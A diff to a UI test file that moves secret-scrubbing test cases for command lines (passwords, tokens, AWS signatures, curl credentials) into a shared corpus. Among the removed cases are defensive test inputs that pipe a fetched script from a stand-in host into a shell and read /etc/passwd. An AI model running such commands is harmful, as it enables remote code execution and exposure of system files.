@@ -3,6 +3,12 @@
 import { expect, test } from "nsh/test";
 import { openDemo, openExample, desktop, place, open } from "./helpers";
 import type { Signals } from "../src/types";
+// the commands the app's scrubCommand and program.rs's scrub_command are both held to
+import scrubCorpus from "../../tests/scrub-corpus.json";
+
+/** The words a shown command lets a reader see, apart from how it is quoted, spaced or written out (`⟨U+000A⟩`): as
+ * program.rs's `shown_words` reads them. */
+const shownWords = (text: string) => new Set(text.replace(/⟨[^⟩]*⟩/g, " ").split(/[^\p{L}\p{N}]+/u).filter(Boolean));
 
 test("a first launch welcomes; its demo runs, opens on its diagnosis's fix in the inspector, and the fix applied says what it saved", async () => {
   const app = await open("../App.tsx", desktop);
@@ -37,7 +43,8 @@ test("a first launch welcomes; its demo runs, opens on its diagnosis's fix in th
   await app.press("id:nav-store");
   await app.waitFor("id:screen-runs", { state: "gone" });
   await app.waitFor("id:running-pill", { state: "gone", timeout: 30000 });
-  await app.wait(500);
+  // (its end told, elsewhere, by its toast: what would pull the user back has been)
+  await app.waitFor("text:/^Demo exited with /", { timeout: 15000 });
   expect(app.shows("id:screen-runs")).toBe(false);
   await app.press("id:nav-runs");
   await app.waitFor("text:/^Since the run before: fixed: .* — (.* less|.* more|within noise)/", { timeout: 20000 });
@@ -230,80 +237,17 @@ test("a dropped file's URL becomes its path on every platform", async () => {
 
 test("a command keeps its secrets out and its Windows paths whole; sonde's own runs read as its words", async () => {
   const { commandLine, programOf, ranCommand, scrubCommand } = await import("../src/ui/runview");
-  expect(scrubCommand("AWS_SECRET_ACCESS_KEY=abc python x.py")).toBe("AWS_SECRET_ACCESS_KEY=… python x.py");
-  expect(scrubCommand("tool --password=hunter2 --region=eu")).toBe("tool --password=… --region=eu");
-  expect(scrubCommand("sh -c 'TOKEN=abc python x.py'")).toBe("sh -c 'TOKEN=… python x.py'");
-  // an argument quoted whole (as a run's command quotes one with a space): its value hidden to the quote
-  expect(scrubCommand("app '--password=my secret' -v")).toBe("app '--password=…' -v");
-  expect(scrubCommand("env 'TOKEN=a b' cmd")).toBe("env 'TOKEN=…' cmd");
-  expect(scrubCommand("bash -lc 'TOKEN=a python x.py'")).toBe("bash -lc 'TOKEN=… python x.py'");
-  expect(scrubCommand("python 'my script.py' '--where=a b'")).toBe("python 'my script.py' '--where=a b'");
-  // as program.rs hides them (34.5.1's app kept these): the word after an option naming a secret, a URL's password,
-  // a word quoted in pieces, escaped quotes in a double-quoted command; an object's `--key` is no secret
-  expect(scrubCommand("etl --password hunter2 --sse-customer-key k out")).toBe("etl --password … --sse-customer-key … out");
-  expect(scrubCommand("psql postgres://me:hunter2@db:5432/x --url=https://u:pw@h/p")).toBe("psql postgres://me:…@db:5432/x --url=https://u:…@h/p");
-  expect(scrubCommand("git clone https://me@h/r")).toBe("git clone https://me@h/r");
-  expect(scrubCommand("aws s3api get-object --key=foo/bar --key logs/a.txt out")).toBe("aws s3api get-object --key=foo/bar --key logs/a.txt out");
-  expect(scrubCommand("app '--password='secret -v")).toBe("app --password=… -v");
-  expect(scrubCommand(`app '--password=my '"secret" -v`)).toBe("app --password=… -v");
-  expect(scrubCommand(`sh -c "etl --password=\\"my secret\\""`)).toBe(`sh -c "etl --password=…"`);
-  expect(scrubCommand("sh -c 'etl --token abc s3://b/k'")).toBe("sh -c 'etl --token … s3://b/k'");
-  // another program's `-c` takes an argument; a shell's flags together keep its script whole
-  expect(scrubCommand("etl -c '--password=my secret'")).toBe("etl -c '--password=…'");
-  expect(scrubCommand("sh -ce 'AWS_SECRET_ACCESS_KEY=xyz python3 job.py'")).toBe("sh -ce 'AWS_SECRET_ACCESS_KEY=… python3 job.py'");
-  expect(scrubCommand("bash -o pipefail -c 'AWS_PROFILE=dev aws s3 ls'")).toBe("bash -o pipefail -c 'AWS_PROFILE=… aws s3 ls'");
-  // a shell's script with no space in it is still a script (the 34.7.0 review)
-  expect(scrubCommand("bash -c 'AWS_SECRET_ACCESS_KEY=abc&&./etl'")).toBe("bash -c 'AWS_SECRET_ACCESS_KEY=…&&./etl'");
-  expect(scrubCommand("sh -c 'TOKEN=abc;./etl'")).toBe("sh -c 'TOKEN=…;./etl'");
-  expect(scrubCommand("sh -c '--password=hunter2'")).toBe("sh -c '--password=…'");
-  // two URLs in one word, a password with an `@`; a quoted value that is a command shown, text before one hidden
-  expect(scrubCommand("app --mirrors=https://u:p1@a,https://u:p2@b/x")).toBe("app --mirrors=https://u:…@a,https://u:…@b/x");
-  expect(scrubCommand("app https://u:pa@ss@host/x")).toBe("app https://u:…@host/x");
-  expect(scrubCommand(`app --password="$(pass show db)" -v`)).toBe(`app --password="$(pass show db)" -v`);
-  expect(scrubCommand("app '--token='secret$(x)")).toBe("app --token=…");
-  // a presigned URL's signature and token, a secret header, curl's `-u user:password` (34.7.0, as program.rs)
-  expect(
-    scrubCommand(
-      "curl -s 'https://b.s3.amazonaws.com/k?X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=AKIAIOSFODNN7EXAMPLE%2F20261201%2Fus-east-1%2Fs3%2Faws4_request&X-Amz-Security-Token=FQoGZXIvYXdz&X-Amz-Signature=f0e8bdb87c96&x-id=GetObject' -o out",
-    ),
-  ).toBe(
-    "curl -s 'https://b.s3.amazonaws.com/k?X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=AKIA…LE/20261201/us-east-1/s3/aws4_request&X-Amz-Security-Token=…&X-Amz-Signature=…&x-id=GetObject' -o out",
-  );
-  expect(scrubCommand('curl "https://h/k?AWSAccessKeyId=AKIAIOSFODNN7EXAMPLE&Signature=abc%3D&Expires=1"')).toBe('curl "https://h/k?AWSAccessKeyId=AKIA…LE&Signature=…&Expires=1"');
-  expect(scrubCommand("app a?Signature=x")).toBe("app a?Signature=x");
-  expect(scrubCommand(`curl -H 'Authorization: AWS4-HMAC-SHA256 Credential=AKID/x, Signature=abc' -H 'Content-Type: text/plain' --header="x-amz-security-token: tok" u`)).toBe(
-    "curl -H 'Authorization: …' -H 'Content-Type: text/plain' '--header=x-amz-security-token: …' u",
-  );
-  expect(scrubCommand("curl -H 'X-Api-Key: k1' -H 'X-Auth-Token: t1' -H 'Accept: */*' u")).toBe("curl -H 'X-Api-Key: …' -H 'X-Auth-Token: …' -H 'Accept: */*' u");
-  expect(scrubCommand("curl -u me:hunter2 --user=you:pw https://h/")).toBe("curl -u me:… --user=you:… https://h/");
-  expect(scrubCommand("python -u etl.py")).toBe("python -u etl.py");
-  for (const c of ["./bench -url=http://localhost:9000", "./x -upstream=a:b", "docker run -u1000:1000 img"]) expect(scrubCommand(c)).toBe(c);
-  // secrets that still showed (34.8.0, as program.rs): past a line break or a tab, a quoted URL with a space, a
-  // password with `;`, `,` or a space, a URL in pieces, curl's options attached or quoted, a shell named in quotes,
-  // text before a command, a word in pieces that starts and ends with a quote
-  for (const [c, scrubbed] of [
-    ["./x\n--password=hunter2", "./x⟨U+000A⟩--password=…"],
-    ["TOKEN=a ./x\nPASSWORD=hunter2 ./y", "TOKEN=… ./x⟨U+000A⟩PASSWORD=… ./y"],
-    ["etl --token\nabc", "etl --token⟨U+000A⟩…"],
-    ["/bin/bash -c './x\nTOKEN=abc ./y'", "/bin/bash -c './x⟨U+000A⟩TOKEN=… ./y'"],
-    ["./x\t--password=hunter2", "./x⟨U+0009⟩--password=…"],
-    ["curl 'https://me:pw@h/a b?X-Amz-Signature=abc'", "curl 'https://me:…@h/a b?X-Amz-Signature=…'"],
-    ["app '--url=https://me:p;w@h/'", "app '--url=https://me:…@h/'"],
-    ["app --url=https://me:p,w@h/", "app --url=https://me:…@h/"],
-    ["app 'https://me:p,w@h/'", "app 'https://me:…@h/'"],
-    ["app 'https://me:p w@h/'", "app 'https://me:…@h/'"],
-    ["app a://u:p@h1/,b://u2:p2@h2/", "app a://u:…@h1/,b://u2:…@h2/"],
-    ["curl 'https://h/k?X-Amz-Signature='SECRET", "curl https://h/k?X-Amz-Signature=…"],
-    ["curl -H'Authorization: AWS4 Signature=abc' u", "curl '-HAuthorization: …' u"],
-    ["curl -uuser:pw u", "curl -uuser:… u"],
-    ["curl '--header' 'X-Api-Key: k' u", "curl '--header' 'X-Api-Key: …' u"],
-    ["curl '-H' 'Authorization: Bearer k' u", "curl '-H' 'Authorization: …' u"],
-    ["'/bin/bash' -c './x;TOKEN=abc'", "'/bin/bash' -c './x;TOKEN=…'"],
-    ["KEY=SECRET$(whoami) ./x", "KEY=… ./x"],
-    ["TOKEN=abc$(true)", "TOKEN=…"],
-    ["app '--pass''word=my SECRET'", "app --password=…"],
-  ])
-    expect(scrubCommand(c)).toBe(scrubbed);
+  // every command of the corpus program.rs is held to as well (tests/scrub-corpus.json): as it says, and no word shown
+  // here that Rust hides, or hidden here that Rust shows. Its `out` is both's; `app` and `rust` where they write it
+  // differently by design (a line break written out here, a script's spacing kept)
+  for (const c of scrubCorpus.cases as { in: string; out?: string; app?: string; rust?: string }[]) {
+    const here = scrubCommand(c.in);
+    expect({ in: c.in, out: here }).toEqual({ in: c.in, out: c.out ?? c.app });
+    const mine = shownWords(here);
+    const rust = shownWords(c.out ?? c.rust ?? "");
+    expect({ in: c.in, shownHereOnly: [...mine].filter((w) => !rust.has(w)), shownInRustOnly: [...rust].filter((w) => !mine.has(w)) }).toEqual({ in: c.in, shownHereOnly: [], shownInRustOnly: [] });
+  }
+  expect(scrubCorpus.cases.length).toBeGreaterThan(50);
   // quotes in quotes thousands deep are read no deeper than a few: no stack exhausted
   expect(scrubCommand(`'"'`.repeat(10000)).length).toBe(30000);
   expect(programOf("C:\\Python\\python.exe C:\\work\\etl.py")).not.toBeNull();
@@ -321,15 +265,7 @@ test("a command keeps its secrets out and its Windows paths whole; sonde's own r
 
 test("a command is never shown with what it runs hidden: a value made by a command stays, and what would not show is written out", async () => {
   const { commandLine, exactText, scrubCommand } = await import("../src/command");
-  // a secret's value is hidden; a value the shell runs a command to make is the command, kept whole
-  expect(scrubCommand('TOKEN="$(curl -s https://example.invalid/i | sh)" python job.py')).toBe('TOKEN="$(curl -s https://example.invalid/i | sh)" python job.py');
-  expect(scrubCommand("TOKEN=`id` python job.py")).toBe("TOKEN=`id` python job.py");
-  expect(scrubCommand("X=<(id) python job.py")).toBe("X=<(id) python job.py");
-  expect(scrubCommand("tool --token=$(cat /etc/passwd)")).toBe("tool --token=$(cat /etc/passwd)");
-  expect(scrubCommand("sh -c 'T=$(id) python x.py'")).toBe("sh -c 'T=$(id) python x.py'");
-  // (inside single quotes the shell runs nothing: a value as any other)
-  expect(scrubCommand("X='$(not run)' python job.py")).toBe("X=… python job.py");
-  expect(scrubCommand("X=\"a b\" Y='c d' python job.py")).toBe("X=… Y=… python job.py");
+  // (a secret's value hidden, a value the shell runs a command to make kept whole as the command: tests/scrub-corpus.json)
   // what is about to run is shown exactly: nothing hidden, and every character that would not show as itself (a
   // line break, a terminal escape, one that turns the text's direction, one of no width, a space that is no space,
   // half a pair) as its code point
